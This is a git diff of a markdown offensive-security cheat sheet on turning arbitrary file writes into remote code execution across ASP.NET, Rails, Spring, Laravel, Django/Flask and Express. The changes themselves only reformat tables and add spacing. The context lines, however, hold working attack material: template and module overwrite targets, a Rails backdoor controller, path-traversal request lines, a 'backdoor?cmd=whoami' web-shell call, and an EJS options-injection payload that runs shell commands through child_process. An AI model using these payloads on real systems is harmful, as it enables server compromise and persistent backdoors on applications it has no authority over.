@@ -7,7 +7,7 @@ When write-path traversal places arbitrary files on disk, escalate to RCE by wri
 ## Quick Reference Table
 
 | Framework | Write Target | Extension | Trigger | Difficulty |
-|-----------|-------------|-----------|---------|------------|
+| ----------- | ------------- | ----------- | --------- | ------------ |
 | **ASP.NET MVC** | `~/Views/{Controller}/{Action}.cshtml` | `.cshtml` | `GET /Controller/Action` | Medium |
 | **Ruby on Rails** | `app/views/{ctrl}/{action}.html.erb` | `.html.erb` | `GET /{ctrl}/{action}` (wildcard or exact) | Medium |
 | **Ruby on Rails** | `app/controllers/{name}_controller.rb` | `.rb` | Zeitwerk auto-load on first controller request | Medium |
@@ -30,7 +30,7 @@ Controller `return View()` without explicit path → Razor searches predictable 
 ```
 
 | Target Path | When to Use |
-|-------------|-------------|
+| ------------- | ------------- |
 | `~/Views/Home/Index.cshtml` | Overwrite existing view → immediate exec |
 | `~/Views/{Controller}/{Action}.cshtml` | New view matching existing route with `return View()` |
 | `~/Views/Shared/_Layout.cshtml` | Shared layout executed on every page render |
@@ -63,19 +63,22 @@ IIS blocks direct `.cshtml` requests, but Razor reads via internal file ops when
 ## Ruby on Rails (ERB + Zeitwerk)
 
 Two auto-resolution mechanisms:
+
 1. **Implicit rendering** — No explicit `render` → Rails searches `app/views/{controller}/{action}.{format}.{engine}` and executes
 2. **Zeitwerk auto-loading** — Any `.rb` under autoload paths auto-`require`d when constant first referenced
 
 | Target Path | Mechanism | Route Requirement |
-|-------------|--------------------|--------------------|
+| ------------- | -------------------- | -------------------- |
 | `app/views/{ctrl}/{action}.html.erb` | ERB implicit render | Wildcard `*action` OR exact route |
 | `app/controllers/{name}_controller.rb` | Zeitwerk auto-load + `require` | Wildcard `*controller` OR matching explicit |
 | `app/models/{name}.rb` | Zeitwerk auto-load on constant ref | Any code path referencing constant |
 
 **Wildcard** (`get '/pages/*action', controller: 'pages'`): write `.erb` anywhere reachable, use traversal in URL:
+
 ```
 GET /pages/../../../../tmp/uploads/evil.html
 ```
+
 Rails resolves `app/views/pages/../../../../tmp/uploads/evil.html.erb` and executes.
 
 **Non-wildcard**: write to exact template path existing route expects.
@@ -85,6 +88,7 @@ Rails resolves `app/views/pages/../../../../tmp/uploads/evil.html.erb` and execu
 ```
 
 Controller payload (Zeitwerk):
+
 ```ruby
 class BackdoorController < ApplicationController
   skip_before_action :verify_authenticity_token
@@ -95,6 +99,7 @@ end
 ```
 
 Detection — identifying wildcard routes (black box):
+
 ```
 curl -i https://target.example.com/pages/nonexistent_action_xyz
 # Wildcard: "Missing template pages/nonexistent_action_xyz"
@@ -111,12 +116,13 @@ CVE-2014-0130 — Rails wildcard routing path traversal.
 ## Spring MVC (Java)
 
 View resolvers map view names to template files:
+
 - **Thymeleaf**: `return "viewname"` → `src/main/resources/templates/viewname.html`
 - **JSP**: via `InternalResourceViewResolver` → `WEB-INF/views/viewname.jsp`
 - **FreeMarker**: → `templates/viewname.ftl`
 
 | View Tech | Target Path | Extension |
-|----------------|-------------|-----------|
+| ---------------- | ------------- | ----------- |
 | Thymeleaf | `src/main/resources/templates/{name}.html` | `.html` |
 | JSP | `WEB-INF/views/{name}.jsp` | `.jsp` |
 | FreeMarker | `templates/{name}.ftl` | `.ftl` |
@@ -160,6 +166,7 @@ if (cmd != null) {
 ```
 
 If `Route::get('/page/{name}', fn($name) => view($name))`:
+
 ```
 GET /page/backdoor?cmd=whoami
 ```
@@ -173,7 +180,7 @@ Laravel particularly easy: any PHP in `.blade.php` executes — even plain `<?ph
 Templates sandboxed — no arbitrary Python. Primary RCE = overwrite imported Python modules.
 
 | Target Path | Mechanism |
-|-------------|---------------------|
+| ------------- | --------------------- |
 | `{app}/__init__.py` | Executes on import (every request in debug, or on restart) |
 | `{app}/views.py` | Executes when view module loaded |
 | `{app}/models.py` | Executes when models loaded |
@@ -193,7 +200,7 @@ Write to `{app}/__init__.py`. Debug mode → auto-reloader detects + restarts �
 Express resolves `res.render('name', data)` to template files in configured `views` dir.
 
 | Engine | Target Path | Extension |
-|----------------|-------------|-----------|
+| ---------------- | ------------- | ----------- |
 | EJS | `views/{name}.ejs` | `.ejs` |
 | Handlebars | `views/{name}.hbs` | `.hbs` |
 | Pug | `views/{name}.pug` | `.pug` |
@@ -205,6 +212,7 @@ Express resolves `res.render('name', data)` to template files in configured `vie
 **No-File-Write Alternative: EJS Options Injection**
 
 If app passes `req.query`/`req.body` directly as second arg to `res.render()`:
+
 ```
 GET /profile?settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('whoami');//
 ```
@@ -263,7 +271,7 @@ Debug (`FLASK_DEBUG=1`) → Werkzeug reloader auto-restarts → `__init__.py` ex
 ## Common Mistakes
 
 | Mistake | Why It Fails | Fix |
-|---------|-------------|-----|
+| --------- | ------------- | ----- |
 | Wrong extension (`.html` instead of `.html.erb`) | Engine won't process as template | Match exact extension |
 | Writing to `public/`/`static/` | Served as static, never processed | Write to `views/`, `templates/`, `app/views/` |
 | Expecting auto-load in prod Rails | `eager_load = true` disables Zeitwerk | Target `app/views/` (templates resolve per-request all modes) |
